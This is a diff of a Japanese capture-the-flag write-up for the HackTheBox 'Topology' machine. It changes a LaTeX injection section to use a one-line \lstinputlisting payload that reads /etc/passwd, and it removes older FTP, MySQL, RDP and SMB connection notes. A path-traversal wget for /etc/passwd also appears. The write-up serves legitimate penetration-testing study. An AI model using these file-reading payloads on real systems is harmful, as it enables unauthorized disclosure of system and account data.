@@ -120,7 +120,8 @@ wget http://stats.topology.htb/files/../etc/passwd
 
 ## Enumulation
 
-特にこれと言ってみつからず。
+いくつか見つかったが、アクセスできず。
+
 ```text
 ┌──(kali㉿kali)-[~/htb/topology]
 └─$ gobuster dir -u stats.topology.htb -w ~/SecLists/Discovery/Web-Content/common.txt   
@@ -140,71 +141,25 @@ https://gitlab.com/pentest-tools/PayloadsAllTheThings/-/tree/master/LaTeX%20Inje
 
 [このページで](http://latex.topology.htb/equation.php)Latex injectionが成立することがわかった。
 
-ただ、１行づつしか見えないため、
-"\read\file to\line"でシフトさせながら画像化していく。
+数式モード($で囲う)と画像化できた。
+いくつかのコマンドは制限がかかっていてエラーになるので、使えるコマンドを試行錯誤で探す必要があった。
 
 ```
-\newread\file
-\openin\file=/etc/passwd
-
-
-\read\file to\line
-
-\text{\line}
-\closein\file
+$\lstinputlisting{/etc/passwd}$
 ```
 
+vdaisley というアカウントがあることがわかった。
 
 
-### FTPに繋いでみる。
 
-```text
-┌──(kali㉿kali)-[~/htb/Crocodile]
-└─$ ftp crocodile.htb                                                         
-```
 
-### MySQLに繋いでみる。
-```text
-$mysql -u root -h 10.129.182.210
-```
 
-### RemoteDesctopに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $xfreerdp /v:10.129.185.113 /cert:ignore /u:Administrator
-```
 
-### SMBに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient -L 10.129.185.108 
-Enter WORKGROUP\htb-meruneru's password: 
 
-	Sharename       Type      Comment
-	---------       ----      -------
-	ADMIN$          Disk      Remote Admin
-	C$              Disk      Default share
-	IPC$            IPC       Remote IPC
-	WorkShares      Disk     
 
-┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient  //10.129.185.108/WorkShares
-Enter WORKGROUP\htb-meruneru's password: 
-Try "help" to get a list of possible commands.
-smb: \> 
-smb: \> ls
-  .                                   D        0  Mon Mar 29 08:22:01 2021
-  ..                                  D        0  Mon Mar 29 08:22:01 2021
-  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
-  James.P                             D        0  Thu Jun  3 08:38:03 2021
 
-smb: \> get Amy.J\worknotes.txt 
-getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
-smb: \> get James.P\flag.txt 
-getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
-smb: \> 
 
-```
+
 
 ### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
 
